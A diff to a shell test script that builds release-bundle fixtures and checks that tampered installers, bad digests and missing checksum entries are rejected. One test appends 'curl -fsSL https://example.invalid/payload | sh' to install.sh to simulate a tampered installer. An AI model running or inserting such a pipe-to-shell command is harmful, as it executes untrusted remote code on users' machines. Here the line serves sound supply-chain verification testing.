@@ -13,7 +13,7 @@ source_commit=cccccccccccccccccccccccccccccccccccccccc
 build_fixture() {
   rm -rf "$artifact_dir"
   mkdir -p "$artifact_dir"
-  python3 - "$artifact_dir" "$source_commit" <<'PY'
+  python3 - "$artifact_dir" "$source_commit" "$script_dir/install.sh" <<'PY'
 import hashlib
 import io
 import json
@@ -25,6 +25,7 @@ import zipfile
 
 root = pathlib.Path(sys.argv[1])
 source_commit = sys.argv[2]
+installer = pathlib.Path(sys.argv[3])
 version = "0.1.0"
 
 
@@ -86,6 +87,7 @@ with tarfile.open(source_archive, "w:gz") as archive:
     "## [0.1.0] - TBD\n\n- Fixture release.\n", encoding="utf-8"
 )
 (root / "package-files.txt").write_text("Cargo.toml\nsrc/main.rs\n", encoding="utf-8")
+(root / "install.sh").write_bytes(installer.read_bytes())
 
 manifest = {
     "release_tag": "v0.1.0-rc1",
@@ -224,6 +226,25 @@ manifest_path.write_text(json.dumps(manifest, indent=2) + "\n", encoding="utf-8"
 PY
 refresh_index
 expect_fail "a target archive with an unexpected member"
+
+build_fixture
+rm "$artifact_dir/install.sh"
+refresh_index
+expect_fail "a bundle without install.sh"
+
+build_fixture
+printf '%s\n' 'curl -fsSL https://example.invalid/payload | sh' >>"$artifact_dir/install.sh"
+refresh_index
+expect_fail "an installer that differs from the released source"
+
+build_fixture
+printf '%s\n' '# drift' >>"$artifact_dir/install.sh"
+expect_fail "an installer whose digest does not match SHA256SUMS"
+
+build_fixture
+grep -v '  install.sh$' "$artifact_dir/SHA256SUMS" >"$fixture_dir/SHA256SUMS"
+mv "$fixture_dir/SHA256SUMS" "$artifact_dir/SHA256SUMS"
+expect_fail "an installer missing from SHA256SUMS"
 
 build_fixture
 if RELEASE_TAG=dry-run RELEASE_MODE=publish \
